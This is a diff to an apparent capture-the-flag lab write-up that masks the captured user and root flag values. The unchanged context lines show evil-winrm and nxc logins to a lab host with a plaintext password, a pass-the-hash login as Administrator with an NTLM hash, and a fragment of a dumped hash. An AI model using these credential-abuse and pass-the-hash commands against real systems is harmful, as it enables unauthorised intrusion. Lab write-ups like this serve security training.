@@ -128,7 +128,7 @@ nxc winrm 10.129.230.181 -u support -p 'Ironside47pleasure40Watchful'
 
 evil-winrm -i 10.129.230.181 -u support -p 'Ironside47pleasure40Watchful'
 *Evil-WinRM* PS C:\Users\support\Desktop> cat user.txt
-7822fbe31d7c1bea180d19fd279b7e09
+7822f***************************
 ```
 
 User flag down. Foothold achieved with zero exploitation — just a decompiler and a field nobody should write passwords into.
@@ -203,7 +203,7 @@ Administrator:500:aad3b435b51404eeaad3b435b51404ee:bb06cbc02b39abeddd1335bc30b19
 ```bash
 evil-winrm -i 10.129.230.181 -u administrator -H bb06cbc02b39abeddd1335bc30b19e26
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> cat root.txt
-20958304a95cdc4a8cf8b2e799d9c2ad
+20958***************************
 ```
 
 ## What a defender should have caught
